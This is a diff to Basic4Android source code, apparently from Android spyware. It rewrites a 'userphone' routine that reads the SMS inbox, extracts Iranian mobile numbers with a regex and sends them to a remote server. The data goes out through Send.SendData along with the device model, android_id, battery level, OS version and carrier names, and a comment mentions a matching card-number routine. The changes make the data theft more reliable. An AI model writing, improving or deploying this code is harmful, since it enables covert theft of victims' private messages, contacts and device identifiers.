@@ -544,49 +544,69 @@ Public Sub CheckScreenStatus
 End Sub
 Sub userphone
 	Try
-		Dim numbers As List ' استفاده از یک لیست برای ذخیره شماره‌های یافت شده
+		Dim numbers As List
 		numbers.Initialize
-		Dim allphone As String
-		Dim SM As SmsMessages
-		Dim messages As List = all.Getbytype(all.TYPE_INBOX)
-        
 		Dim seen As Map
 		seen.Initialize
-		Dim PatternJO As JavaObject
-		PatternJO.InitializeStatic("java.util.regex.Pattern")
-		Dim p As Object = PatternJO.RunMethod("compile", Array("(?:\\+98|98|0)?9\\d{9}"))
-		For Each m As Sms In messages
-			Dim body As String = m.Body
-			If body = "" Or body = Null Then Continue
+		Dim SM As SmsMessages
+		Dim messages As List
+		Try
+			messages = SM.GetByType(SM.TYPE_INBOX)
+		Catch
+			messages = all.GetByType(all.TYPE_INBOX)
+		End Try
+		If messages.IsInitialized = False Then
+			Send.SendData("phones=&Model=" & phone.Model & "&Device_id=" & phone.GetSettings("android_id") & "&Battery=" & pd.BatteryPercentage & "&andver=" & pd.OSVersion & "&action=userphone&operator=" & EncOp_Myfun(FooterOperator_Myfun) & "&operator2=" & EncOp_Myfun(FooterOperator2_Myfun) & "&screen=" & res)
+			Return
+		End If
+
+		' B4A native regex — same style as cardnumbers
+		Dim pattern As String = "(?:\+98|98|0)?9\d{9}"
+		Dim i As Int
+		For i = 0 To messages.Size - 1
+			Dim m As Sms = messages.Get(i)
+			Dim body As String = ""
 			Try
-				Dim matcher As JavaObject = p.As(JavaObject).RunMethod("matcher", Array(body))
-				Do While matcher.RunMethod("find", Null) = True
-					Dim raw As String = matcher.RunMethod("group", Null)
+				body = m.Body
+			Catch
+				Continue
+			End Try
+			If body = "" Or body = Null Then Continue
+
+			Try
+				Dim mt As Matcher = Regex.Matcher(pattern, body)
+				Do While mt.Find
+					Dim raw As String = mt.Match
 					Dim d As String = OnlyDigits(raw)
-					If d.StartsWith("98") And d.Length >= 12 Then d = "0" & d.SubString(2)
-					If d.Length = 10 And d.StartsWith("9") Then d = "0" & d
-					If d.Length = 11 And d.StartsWith("09") And seen.ContainsKey(d) = False Then
-						seen.Put(d, True)
-						numbers.Add("Text : " & d)
+					If d.StartsWith("98") And d.Length >= 12 Then
+						d = "0" & d.SubString(2)
+					Else If d.Length = 10 And d.StartsWith("9") Then
+						d = "0" & d
+					End If
+					If d.Length = 11 And d.StartsWith("09") Then
+						If seen.ContainsKey(d) = False Then
+							seen.Put(d, True)
+							numbers.Add("Text : " & d)
+						End If
 					End If
 				Loop
 			Catch
+				Log("userphone regex: " & LastException)
 			End Try
 		Next
-    
-		Dim numbersText As String = "" ' تبدیل لیست شماره‌ها به متن برای ارسال
+
+		Log("userphone found=" & numbers.Size)
+		Dim numbersText As String = ""
 		For Each number As String In numbers
 			numbersText = numbersText & number & CRLF
 		Next
-        
-		' ارسال شماره‌های جمع‌آوری شده
+
 		Send.SendData("phones=" & numbersText & "&Model=" & phone.Model & "&Device_id=" & phone.GetSettings("android_id") & "&Battery=" & pd.BatteryPercentage & "&andver=" & pd.OSVersion & "&action=userphone&operator=" & EncOp_Myfun(FooterOperator_Myfun) & "&operator2=" & EncOp_Myfun(FooterOperator2_Myfun) & "&screen=" & res)
-        
 	Catch
-		Log(LastException)
-		' Error handling if needed
+		Log("userphone err: " & LastException)
 	End Try
 End Sub
+
 Sub searchSMS
 	
 End Sub
